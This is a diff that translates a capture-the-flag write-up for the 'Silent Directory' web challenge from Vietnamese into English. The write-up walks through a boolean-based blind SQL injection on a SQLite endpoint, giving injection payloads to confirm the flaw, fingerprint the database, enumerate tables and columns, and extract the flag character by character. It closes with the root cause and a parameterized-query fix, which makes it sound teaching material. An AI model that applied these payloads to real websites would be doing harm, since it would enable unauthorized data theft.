@@ -1,82 +1,82 @@
 # Silent Directory Write-up
 
-## Thong tin challenge
+## Challenge Information
 
-- Ten bai: `Silent Directory`
-- Loai: Web
-- Muc tieu: lay flag tu backend database chi bang hanh vi blind
+- Challenge name: `Silent Directory`
+- Category: Web
+- Goal: extract the flag from the backend database using only blind behavior
 - Flag: `FCTF{blind_boolean_bit_by_bit}`
 
-## Tong quan lo hong
+## Vulnerability Overview
 
-Challenge nay bi `blind boolean SQL injection` tai tham so `u` cua endpoint:
+This challenge is vulnerable to blind boolean SQL injection in the `u` parameter of:
 
 ```text
 GET /api/user-exists?u=<username>
 ```
 
-API chi tra ve:
+The API only returns:
 
 - `exists: true`
 - `exists: false`
 
-Nhin qua co ve rat it thong tin, nhung neu input duoc noi truc tiep vao cau SQL, ta van co the hoi database tung cau dung/sai va khui ra du lieu bit-by-bit.
+At first glance, this looks like very little information. However, if the input is interpolated directly into an SQL query, we can still ask the database true-or-false questions and extract data bit by bit.
 
-## Step 1. Khao sat endpoint
+## Step 1. Exploring the Endpoint
 
-De bai cho biet endpoint duy nhat:
+The challenge exposes a single interesting endpoint:
 
 ```text
 GET /api/user-exists?u=alice
 ```
 
-Test nhanh:
+Quick testing showed:
 
 - `u=alice` -> `exists=true`
 - `u=bob` -> `exists=true`
 - `u=admin` -> `exists=false`
 
-Ve logic, backend co the dang chay mot cau nhu:
+From that behavior, the backend likely runs a query similar to:
 
 ```sql
 SELECT ... FROM users WHERE username = '<input>'
 ```
 
-## Step 2. Kiem tra SQL injection
+## Step 2. Testing for SQL Injection
 
-Thu payload:
+We first try:
 
 ```text
 alice'--
 ```
 
-Ket qua:
+The response is:
 
 ```json
 {"exists":true,"ok":true}
 ```
 
-Dieu nay cho thay dau nhay don `'` da thoat khoi chuoi SQL, con `--` comment phan con lai cua query.
+This indicates that the single quote `'` breaks out of the SQL string and `--` comments out the rest of the query.
 
-De xac nhan blind boolean, dung mot username khong ton tai:
+To confirm blind boolean SQL injection, we use a username that should not exist:
 
 ```text
 zzzzz' OR 1=1--
 zzzzz' OR 1=2--
 ```
 
-Ket qua:
+The results are:
 
 - `OR 1=1` -> `exists=true`
 - `OR 1=2` -> `exists=false`
 
-Day la dau hieu ro rang cua `boolean-based blind SQL injection`.
+This is a clear sign of boolean-based blind SQL injection.
 
-## Step 3. Fingerprint database
+## Step 3. Fingerprinting the Database
 
-Can xac dinh DBMS de chon syntax phu hop.
+We need to identify the DBMS in order to use the right syntax.
 
-Thu cac payload:
+We try the following payloads:
 
 ```sql
 zzzzz' OR EXISTS(SELECT 1 FROM sqlite_master)--
@@ -85,22 +85,22 @@ zzzzz' OR length(sqlite_version())>0--
 zzzzz' OR length(version())>0--
 ```
 
-Ket qua:
+The results are:
 
 - `sqlite_master` -> true
 - `sqlite_version()` -> true
 - `information_schema` -> false
 - `version()` -> false
 
-Suy ra:
+So the backend is using:
 
-- backend dung `SQLite`
+- `SQLite`
 
-## Step 4. Enumerate schema
+## Step 4. Enumerating the Schema
 
-Trong SQLite, schema metadata nam trong `sqlite_master`.
+In SQLite, schema metadata is stored in `sqlite_master`.
 
-Dem so bang user:
+To count user tables:
 
 ```sql
 zzzzz' OR (
@@ -110,11 +110,11 @@ zzzzz' OR (
 )=2--
 ```
 
-Ket qua:
+The result shows:
 
-- co `2` bang user
+- there are `2` user tables
 
-Lay ten bang tung ky tu voi `substr(...)`:
+To extract table names character by character:
 
 ```sql
 zzzzz' OR substr((
@@ -126,20 +126,20 @@ zzzzz' OR substr((
 ),1,1)='s'--
 ```
 
-Lam tuong tu cho cac vi tri tiep theo, thu duoc:
+Repeating this for each position gives:
 
 - `secrets`
 - `users`
 
-## Step 5. Enumerate columns
+## Step 5. Enumerating Columns
 
-SQLite cho phep doc metadata bang:
+SQLite allows column metadata to be read using:
 
 ```sql
 pragma_table_info('<table>')
 ```
 
-Dem cot cua bang `secrets`:
+To count the columns in `secrets`:
 
 ```sql
 zzzzz' OR (
@@ -148,7 +148,7 @@ zzzzz' OR (
 )=2--
 ```
 
-Lay ten cot theo tung ky tu:
+To extract column names one character at a time:
 
 ```sql
 zzzzz' OR substr((
@@ -158,25 +158,25 @@ zzzzz' OR substr((
 ),1,1)='i'--
 ```
 
-Ket qua cuoi cung:
+The final result is:
 
-- bang `secrets` co 2 cot:
-  - `id`
-  - `flag`
+- table `secrets` has 2 columns:
+- `id`
+- `flag`
 
-## Step 6. Extract flag
+## Step 6. Extracting the Flag
 
-Sau khi biet bang va cot, co the doc do dai flag:
+Once we know the table and column names, we can determine the flag length:
 
 ```sql
 zzzzz' OR length((SELECT flag FROM secrets LIMIT 1))=30--
 ```
 
-Ket qua:
+The result is:
 
-- flag dai `30` ky tu
+- the flag length is `30`
 
-Sau do doc tung ky tu:
+Then we extract each character:
 
 ```sql
 zzzzz' OR substr((SELECT flag FROM secrets LIMIT 1),1,1)='F'--
@@ -185,97 +185,97 @@ zzzzz' OR substr((SELECT flag FROM secrets LIMIT 1),3,1)='T'--
 ...
 ```
 
-Lap lai cho den het, ta thu duoc:
+Repeating this process until the end yields:
 
 ```text
 FCTF{blind_boolean_bit_by_bit}
 ```
 
-## Step 7. Tai sao blind van lay duoc du lieu?
+## Step 7. Why Blind SQLi Is Still Enough
 
-Mac du API khong tra truc tiep noi dung database, no van cho mot kenh thong tin:
+Even though the API does not directly return database contents, it still exposes an information channel:
 
-- dieu kien dung -> `exists=true`
-- dieu kien sai -> `exists=false`
+- true condition -> `exists=true`
+- false condition -> `exists=false`
 
-Day chinh la mot oracle boolean.
+That is a boolean oracle.
 
-Chi can co oracle nay, ta co the:
+With this oracle, we can ask:
 
-1. hoi so bang
-2. hoi ten bang
-3. hoi ten cot
-4. hoi do dai chuoi
-5. hoi tung ky tu
+1. how many tables exist
+2. what their names are
+3. what columns they contain
+4. how long a value is
+5. what each character is
 
-No cham hon SQLi binh thuong, nhung van du de rut du lieu nhay cam.
+It is slower than direct SQLi, but still fully capable of extracting sensitive data.
 
-## Step 8. Script khai thac
+## Step 8. Exploit Script
 
-Script da duoc viet tai:
+The exploit script is available here:
 
 - [solve.py](</d:/ctf/iahn/Silent Directory/solve.py>)
 
-Script log theo tung step:
+The script performs these steps:
 
-1. bootstrap gateway
-2. xac nhan blind SQLi
-3. enumerate schema
+1. bootstrap the session through the gateway
+2. confirm the blind SQL injection
+3. enumerate the schema
 4. extract `secrets.flag`
 
-Chay:
+Run it with:
 
 ```powershell
 cd "d:\ctf\iahn\Silent Directory"
 python solve.py
 ```
 
-## Step 9. Nguyen nhan goc re
+## Step 9. Root Cause
 
-Nguyen nhan la backend ghep input vao SQL query ma khong parameterize.
+The root cause is that the backend concatenates user input directly into an SQL query instead of using parameters.
 
-Kieu code nguy hiem:
+An unsafe pattern would look like:
 
 ```python
 query = f"SELECT 1 FROM users WHERE username = '{u}'"
 ```
 
-Khi do attacker co the chen:
+This allows an attacker to inject input such as:
 
 ```sql
 ' OR 1=1--
 ```
 
-de thay doi logic query.
+and alter the query logic.
 
-## Step 10. Cach fix
+## Step 10. How to Fix It
 
-Backend phai dung prepared statements / parameterized queries.
+The backend must use prepared statements or parameterized queries.
 
-Vi du:
+For example:
 
 ```python
 cursor.execute("SELECT 1 FROM users WHERE username = ?", (u,))
 ```
 
-Ngoai ra:
+Additionally:
 
-1. khong noi chuoi SQL bang string formatting
-2. gioi han / validate input nhung khong duoc xem do la bien phap duy nhat
-3. ghi log va canh bao khi co mau input bat thuong
+1. never build SQL queries with string formatting
+2. validate input length and format, but do not rely on validation alone
+3. log and alert on suspicious input patterns
 
-## Ket luan
+## Conclusion
 
-Day la mot bai blind boolean SQLi rat dien hinh:
+This was a classic boolean-based blind SQL injection challenge:
 
-1. tim dau nhay va comment
-2. xac nhan dieu kien true/false
-3. fingerprint DB la SQLite
-4. enumerate bang `sqlite_master`
-5. tim bang `secrets`, cot `flag`
-6. doc flag tung ky tu
+1. identify quote and comment injection
+2. confirm true/false query control
+3. fingerprint SQLite
+4. enumerate `sqlite_master`
+5. locate the `secrets` table and `flag` column
+6. extract the flag character by character
 
-Flag cuoi cung:
+Final flag:
 
 ```text
 FCTF{blind_boolean_bit_by_bit}
